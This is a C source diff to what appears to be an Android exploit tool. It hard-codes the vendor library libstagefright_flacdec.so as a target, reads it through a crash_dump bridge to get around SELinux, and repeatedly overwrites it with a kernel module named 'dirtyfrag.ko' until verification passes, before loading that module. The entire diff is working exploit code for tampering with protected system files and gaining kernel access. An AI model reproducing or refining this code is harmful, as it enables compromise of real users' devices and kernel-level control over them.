@@ -55,6 +55,8 @@ void reportfmt(struct Reporter *r, const char *fmt, ...) {
 }
 
 static const char kCrashDump[] = "/apex/com.android.runtime/bin/crash_dump64";
+static const char kHzH4KoTarget[] = "/vendor/lib64/libstagefright_flacdec.so";
+static const off_t kHzH4KoTargetBytes = 106120;
 static char    *libcxx_ko_target;
 static uint8_t *libcxx_soft_reboot;
 
@@ -442,6 +444,10 @@ static int patch_checked(const char *path, const char *payload, size_t len,
 }
 
 static int patch_ko(struct Reporter *reporter) {
+    if (strcmp(libcxx_ko_target, kHzH4KoTarget) != 0) {
+        REPORTLN("unsupported HZH4 vendor target: %s", libcxx_ko_target);
+        return 1;
+    }
     /* pick KO image */
     int andr = 0, major = 0, minor = 0;
     if (read_device_versions(&andr, &major, &minor) != 0) {
@@ -468,6 +474,18 @@ static int patch_ko(struct Reporter *reporter) {
     free(sh_buf);
     if (ret) { REPORTLN("patch #1 failed: %d", ret); return ret; }
 
+    /* Java stat may be hidden by SELinux. Prove through the crash_dump
+     * bridge that the exact HZH4 target is readable and reaches its
+     * inventory-backed final block before modifying the vendor file. */
+    uint8_t target_probe[16];
+    if (read_vendor_content(kHzH4KoTargetBytes - 16, target_probe, reporter) < 0) {
+        REPORTLN("HZH4 vendor target is absent, unreadable, or smaller than %ldB",
+                 (long)kHzH4KoTargetBytes);
+        return -1;
+    }
+    REPORTLN("* HZH4 vendor target readable through crash_dump (>= %ldB)",
+             (long)kHzH4KoTargetBytes);
+
     size_t ko_len_padded;
     char *ko_buf = pad16(ko->start, (size_t)(ko->end - ko->start), &ko_len_padded);
     if (!ko_buf) return -1;
@@ -477,6 +495,7 @@ static int patch_ko(struct Reporter *reporter) {
      * (service never drains its encap socket): rewrite + re-verify until
      * clean, recomputing IVs from current content each round. */
     int round;
+    int verified = 0;
     for (round = 0; round < 5; round++) {
     REPORTLN("* patch #2 round %d (%s <- dirtyfrag.ko, %zu bytes)", round, libcxx_ko_target, ko_len_padded);
     ret = patch_file_cbc(libcxx_ko_target, ko_buf, ko_len_padded, 0, 1, reporter);
@@ -498,10 +517,16 @@ static int patch_ko(struct Reporter *reporter) {
             }
         }
         REPORTLN("verify: %zu/%zu bad blocks", bad, ko_len_padded / 16);
-        if (!bad)
+        if (!bad) {
+            verified = 1;
             break;
+        }
         usleep(200000);
     }
+    }
+    if (!ret && !verified) {
+        REPORTLN("patch #2 verification failed after %d rounds; refusing to load a partial KO", round);
+        ret = -1;
     }
     free(ko_buf);
     return ret;
